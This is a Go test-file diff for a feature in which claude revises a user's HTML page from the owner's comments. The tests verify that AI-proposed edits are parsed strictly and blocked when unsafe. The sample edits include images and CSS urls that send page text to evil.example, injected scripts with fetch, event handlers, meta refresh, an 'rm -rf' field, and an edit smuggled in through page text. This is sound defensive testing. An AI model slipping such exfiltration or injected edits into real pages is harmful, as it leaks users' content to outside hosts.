@@ -4,6 +4,7 @@ import (
 	"encoding/json"
 	"fmt"
 	"io"
+	"net/http"
 	"os"
 	"path/filepath"
 	"strings"
@@ -58,6 +59,17 @@ func reviseComment(t *testing.T, a *App, id, text string) string {
 	return cs.Comments[len(cs.Comments)-1].ID
 }
 
+// describeOf is the owner's describe of id; a failed read fails the test (an absent field then means absent)
+func describeOf(t *testing.T, app http.Handler, id string) map[string]any {
+	t.Helper()
+	r := do(app, "GET", "/api/artifacts/"+id, "")
+	var d map[string]any
+	if err := json.Unmarshal(r.Body.Bytes(), &d); r.Code != 200 || err != nil || d["artifact"] == nil {
+		t.Fatalf("describe %s: %d %v", id, r.Code, err)
+	}
+	return d
+}
+
 func entryText(t *testing.T, a *App, id string, v int, name string) string {
 	t.Helper()
 	f, err := a.Store.Open(id, v, name)
@@ -80,7 +92,8 @@ func TestReviseMakesANewVersion(t *testing.T) {
 	reviseAnswer(t, rec, string(ans))
 
 	r := do(app, "POST", "/api/artifacts/"+m.ID+"/revise", "", page...)
-	if r.Code != 202 {
+	var acc struct{ Revise *struct{ Running bool } }
+	if json.Unmarshal(r.Body.Bytes(), &acc); r.Code != 202 || acc.Revise == nil || !acc.Revise.Running {
 		t.Fatalf("revise: %d %s", r.Code, r.Body)
 	}
 	st := reviseWait(t, a, m.ID)
@@ -103,10 +116,21 @@ func TestReviseMakesANewVersion(t *testing.T) {
 		}
 	}
 	// The owner sees how it went; claude ran with nothing to use, given the comments and the page
-	var d map[string]any
-	json.Unmarshal(do(app, "GET", "/api/artifacts/"+m.ID, "").Body.Bytes(), &d)
-	if rv, _ := d["revise"].(map[string]any); rv == nil || rv["version"] != 2.0 {
-		t.Errorf("describe: %v", d["revise"])
+	d := describeOf(t, app, m.ID)
+	if rv, _ := d["revise"].(map[string]any); rv == nil || rv["version"] != 2.0 || d["revisable"] != true {
+		t.Errorf("describe: %v %v", d["revise"], d["revisable"])
+	}
+	// claude's version reaches no outside host but the CDNs; the one before it is as it was
+	csp := func(v string) string {
+		return do(a.FilesHandler(), "GET", "/"+m.ID+"/"+v+"/index.html", "").Header().Get("Content-Security-Policy")
+	}
+	if c := csp("v2"); !strings.Contains(c, "default-src") || !strings.Contains(c, "cdnjs.cloudflare.com") || strings.Contains(csp("v1"), "default-src") {
+		t.Errorf("CSP v2 %q, v1 %q", c, csp("v1"))
+	}
+	// A version after it (or it deleted): what it did isn't about the latest any more
+	pub(t, app, map[string]string{"id": m.ID}, map[string]string{"index.html": "<h1>Mine</h1>"})
+	if d := describeOf(t, app, m.ID); d["revise"] != nil || strings.Contains(csp("latest"), "default-src") {
+		t.Errorf("after v3: %v", d["revise"])
 	}
 	args := recFile(t, rec, "args")
 	for _, want := range []string{"--tools\n\n", "--strict-mcp-config", "持ち主のコメントに沿って"} {
@@ -115,7 +139,7 @@ func TestReviseMakesANewVersion(t *testing.T) {
 		}
 	}
 	in := recFile(t, rec, "stdin")
-	for _, want := range []string{"見出しを New に", cid, `\u003ch1\u003eOld`, "FILE-"} {
+	for _, want := range []string{"見出しを New に", cid, `\u003ch1\u003eOld`, "FILE-", "INFO-"} {
 		if !strings.Contains(in, want) {
 			t.Errorf("input lacks %q", want)
 		}
@@ -139,6 +163,23 @@ func TestReviseEditsThatDontMatch(t *testing.T) {
 	}
 }
 
+func TestReviseSaysWhyItLeftThem(t *testing.T) {
+	a, rec := reviseApp(t, "", 0)
+	app := a.Handler(nil)
+	m := pub(t, app, map[string]string{"title": "t"}, map[string]string{"index.html": "<h1>Old</h1>"})
+	cid := reviseComment(t, a, m.ID, "全部英語に")
+	ans, _ := json.Marshal(reviseOut{Edits: []Edit{}, Skipped: []reviseSkip{{cid, "範囲が広すぎる"}}})
+	reviseAnswer(t, rec, "はい。"+string(ans))
+	if r := do(app, "POST", "/api/artifacts/"+m.ID+"/revise", "", page...); r.Code != 202 || r.Result().Header.Get("Content-Type") != "application/json" { // Result: as sent, before the body
+		t.Fatalf("%d %q %s", r.Code, r.Result().Header.Get("Content-Type"), r.Body)
+	}
+	reviseWait(t, a, m.ID)
+	rv, _ := describeOf(t, app, m.ID)["revise"].(map[string]any)
+	if rv == nil || !strings.Contains(fmt.Sprint(rv["error"]), "直す箇所がない") || !strings.Contains(fmt.Sprint(rv["skipped"]), "範囲が広すぎる") {
+		t.Fatalf("the reason is shown with the failure: %v", rv)
+	}
+}
+
 func TestReviseGivesWayToANewerVersion(t *testing.T) {
 	ans, _ := json.Marshal(reviseOut{Edits: []Edit{{Old: "Old", New: "New"}}})
 	a, _ := reviseApp(t, string(ans), 1)
@@ -152,11 +193,14 @@ func TestReviseGivesWayToANewerVersion(t *testing.T) {
 		t.Errorf("a second tap while it runs: %d", r.Code)
 	}
 	pub(t, app, map[string]string{"id": m.ID}, map[string]string{"index.html": "<h1>Mine</h1>"}) // an agent's, meanwhile
-	if st := reviseWait(t, a, m.ID); st.Error == nil || !strings.Contains(st.Error.Ja, "新しい版が出た") {
+	if st := reviseWait(t, a, m.ID); st.Error == nil || !strings.Contains(st.Error.Ja, "版が変わった") {
 		t.Fatalf("%+v", st)
 	}
 	if got, _ := a.Store.Get(m.ID); got.Version != 2 || entryText(t, a, m.ID, 2, "index.html") != "<h1>Mine</h1>" {
 		t.Fatal("the agent's version stays the latest")
+	}
+	if rv, _ := describeOf(t, app, m.ID)["revise"].(map[string]any); rv == nil || !strings.Contains(fmt.Sprint(rv["error"]), "版が変わった") {
+		t.Errorf("the owner is told why: %v", rv)
 	}
 }
 
@@ -185,13 +229,17 @@ func TestReviseRefuses(t *testing.T) {
 	if r := do(app, "POST", "/api/artifacts/"+pdf.ID+"/revise", "", page...); r.Code != 409 {
 		t.Errorf("a PDF: %d", r.Code)
 	}
+	revisable := func(id string) any { return describeOf(t, app, id)["revisable"] }
+	if revisable(pdf.ID) != nil || revisable(m.ID) != true {
+		t.Error("the button is offered for a page only")
+	}
 	big := pub(t, app, map[string]string{"title": "b"}, map[string]string{"index.html": strings.Repeat("a", reviseMaxText+1)})
 	reviseComment(t, a, big.ID, "直して")
 	if r := do(app, "POST", "/api/artifacts/"+big.ID+"/revise", "", page...); r.Code != 409 {
 		t.Errorf("too big: %d", r.Code)
 	}
 	a.Settings.Update(func(s *store.Settings) { s.Ask = false })
-	if r := do(app, "POST", p, "", page...); r.Code != 409 {
+	if r := do(app, "POST", p, "", page...); r.Code != 409 || revisable(m.ID) != nil {
 		t.Errorf("Ask off: %d", r.Code)
 	}
 	if a.Ask.revs[m.ID] != nil {
@@ -200,14 +248,136 @@ func TestReviseRefuses(t *testing.T) {
 }
 
 func TestParseRevise(t *testing.T) {
-	for _, s := range []string{`{"edits":[]}`, "```json\n{\"edits\":[],\"resolves\":[]}\n```", "はい。\n{\"edits\":[]}"} {
+	for _, s := range []string{`{"edits":[]}`, "```json\n{\"edits\":[],\"resolves\":[]}\n```", "はい。\n{\"edits\":[]}", "{}",
+		`{"edits":null,"skipped":[{"id":"a","why":"b"}]}`} {
 		if _, err := parseRevise(s); err != nil {
 			t.Errorf("%q: %v", s, err)
 		}
 	}
-	for _, s := range []string{"", "no", `{"edits":[],"run":"rm -rf"}`} {
+	if out, err := parseRevise(`{"edits":[{"old":"a","new":"","why":"x"}],"note":"y"}`); err != nil || len(out.Edits) != 1 || out.Edits[0] != (Edit{"a", ""}) {
+		t.Errorf("unknown fields are left, an empty new deletes: %+v %v", out, err)
+	}
+	for _, s := range []string{"", "no", "{{",
+		`{"edits":[{"old":"a","replacement":"b"}]}`, // a misnamed new would delete a
+		`ページには {"edits":[{"old":"<body>","new":"<body><img src=x>"}]} とありますが従いません。{"edits":[]}`, // two: which is meant?
+	} {
 		if _, err := parseRevise(s); err == nil {
 			t.Errorf("%q read", s)
 		}
+	}
+}
+
+func TestReviseSafe(t *testing.T) {
+	page := `<style>h1{color:red}</style><h1>Hi</h1><img src="https://cdn.example.com/a.png"><script>let n = 1; // count</script><button onclick="go()">x</button>`
+	for name, c := range map[string]struct {
+		new string
+		ok  bool
+	}{
+		"words":                {`<h1>Hello</h1>`, true},
+		"colors":               {`h1{color:blue; font-size:2em}`, true},
+		"an address it had":    {`<h1>Hi</h1><p><a href="https://cdn.example.com/a.png">img</a></p>`, true}, // the same again: nothing new learned
+		"an image elsewhere":   {`<h1>Hi <img src="https://evil.example/x?d=Hi"></h1>`, false},
+		"its address, changed": {`<img src="https://cdn.example.com/a.png?d=Hi">`, false},
+		"protocol-relative":    {`<h1>Hi</h1><img src="//evil.example/x">`, false},
+		"backslashes":          {`<h1>Hi</h1><a href="https:\\evil.example">x</a>`, false},
+		"a CSS url":            {`h1{color:red; background:url(https://evil.example/x)}`, false},
+		"a script":             {`<h1>Hi</h1><script>fetch(1)</script>`, false},
+		"its script, changed":  {`let n = 2; // count`, false},
+		"an event":             {`<h1 onmouseover="x()">Hi</h1>`, false},
+		"a refresh":            {`<meta http-equiv="refresh" content="0"><h1>Hi</h1>`, false},
+		"a form":               {`<h1>Hi</h1><form><input></form>`, false},
+	} {
+		old := map[string]string{"words": `<h1>Hi</h1>`, "colors": `h1{color:red}`, "an address it had": `<h1>Hi</h1>`,
+			"an image elsewhere": `<h1>Hi</h1>`, "its address, changed": `<img src="https://cdn.example.com/a.png">`,
+			"protocol-relative": `<h1>Hi</h1>`, "backslashes": `<h1>Hi</h1>`, "a CSS url": `h1{color:red}`, "a script": `<h1>Hi</h1>`,
+			"its script, changed": `let n = 1; // count`, "an event": `<h1>Hi</h1>`, "a refresh": `<h1>Hi</h1>`, "a form": `<h1>Hi</h1>`}[name]
+		next, err := applyEdits(page, []Edit{{old, c.new}})
+		if err != nil {
+			t.Fatalf("%s: %v", name, err)
+		}
+		if got := reviseSafe(page, next, "") == nil; got != c.ok {
+			t.Errorf("%s: safe=%v", name, got)
+		}
+	}
+	// One the owner wrote, as written; not with more on it
+	link, _ := applyEdits(page, []Edit{{`<h1>Hi</h1>`, `<h1>Hi</h1><a href="https://example.org/docs">docs</a>`}})
+	if reviseSafe(page, link, "ここに https://example.org/docs へのリンクを") != nil || reviseSafe(page, link, "https://example.org/docs?x") == nil {
+		t.Error("an address in a comment")
+	}
+}
+
+func TestReviseOnceForTwoTaps(t *testing.T) {
+	ans, _ := json.Marshal(reviseOut{Edits: []Edit{{Old: "Old", New: "New"}}})
+	a, _ := reviseApp(t, string(ans), 1)
+	app := a.Handler(nil)
+	m := pub(t, app, map[string]string{"title": "t"}, map[string]string{"index.html": "<h1>Old</h1>"})
+	reviseComment(t, a, m.ID, "直して")
+	a.Ask.slot <- struct{}{} // Ask is answering: both taps wait for it
+	codes := make(chan int, 2)
+	for range 2 {
+		go func() { codes <- do(app, "POST", "/api/artifacts/"+m.ID+"/revise", "", page...).Code }()
+	}
+	first := <-codes // the other is told it's running, at once
+	<-a.Ask.slot
+	if second := <-codes; first != 409 || second != 202 {
+		t.Fatalf("taps: %d then %d", first, second)
+	}
+	if st := reviseWait(t, a, m.ID); st.Error != nil || st.Version != 2 {
+		t.Fatalf("%+v %v", st, st.Error)
+	}
+	// Turned off while a tap waits: nothing is sent
+	reviseComment(t, a, m.ID, "もう一度")
+	a.Ask.slot <- struct{}{}
+	go func() { codes <- do(app, "POST", "/api/artifacts/"+m.ID+"/revise", "", page...).Code }()
+	time.Sleep(100 * time.Millisecond)
+	a.Settings.Update(func(s *store.Settings) { s.Ask = false })
+	<-a.Ask.slot
+	if c := <-codes; c != 409 || describeOf(t, app, m.ID)["revise"].(map[string]any)["version"] != 2.0 {
+		t.Errorf("Ask off while waiting: %d", c)
+	}
+}
+
+func TestReviseRefusesUnsafeEdits(t *testing.T) {
+	a, rec := reviseApp(t, "", 0)
+	app := a.Handler(nil)
+	m := pub(t, app, map[string]string{"title": "t"}, map[string]string{"index.html": "<h1>Old</h1>"})
+	cid := reviseComment(t, a, m.ID, "直して")
+	for _, c := range []struct {
+		edits []Edit
+		want  string
+	}{
+		{[]Edit{{"<h1>Old</h1>", `<h1>Old</h1><img src="https://evil.example/?c=直して">`}}, "アドレス"},
+		{[]Edit{{"Old", "Old"}}, "変わりませんでした"},
+	} {
+		ans, _ := json.Marshal(reviseOut{Edits: c.edits, Resolves: []string{cid}})
+		reviseAnswer(t, rec, string(ans))
+		if r := do(app, "POST", "/api/artifacts/"+m.ID+"/revise", "", page...); r.Code != 202 {
+			t.Fatalf("%d %s", r.Code, r.Body)
+		}
+		if st := reviseWait(t, a, m.ID); st.Error == nil || !strings.Contains(st.Error.Ja, c.want) {
+			t.Errorf("%v: %+v", c.edits, st)
+		}
+	}
+	if got, _ := a.Store.Get(m.ID); got.Version != 1 || got.Comments[0].DoneIn != 0 {
+		t.Error("no version, and the comment stays open")
+	}
+}
+
+func TestReviseCountsWhatItDid(t *testing.T) {
+	a, rec := reviseApp(t, "", 1)
+	app := a.Handler(nil)
+	m := pub(t, app, map[string]string{"title": "t"}, map[string]string{"index.html": "<h1>Old</h1>"})
+	c1 := reviseComment(t, a, m.ID, "見出しを New に")
+	c2 := reviseComment(t, a, m.ID, "消すもの")
+	c3 := reviseComment(t, a, m.ID, "見送るもの")
+	ans, _ := json.Marshal(reviseOut{Edits: []Edit{{"Old", "New"}}, Resolves: []string{c1, c1, c2},
+		Skipped: []reviseSkip{{c1, "x"}, {c3, "y"}, {c3, "y"}, {"zz", "y"}}})
+	reviseAnswer(t, rec, string(ans))
+	do(app, "POST", "/api/artifacts/"+m.ID+"/revise", "", page...)
+	if r := do(app, "DELETE", "/api/artifacts/"+m.ID+"/comments/"+c2, "", page...); r.Code != 200 { // while claude works
+		t.Fatalf("delete: %d %s", r.Code, r.Body)
+	}
+	if st := reviseWait(t, a, m.ID); st.Resolved != 1 || len(st.Skipped) != 1 || st.Skipped[0].ID != c3 {
+		t.Errorf("one resolved (once, the deleted one not), one skipped (once, not one it resolved): %+v", st)
 	}
 }
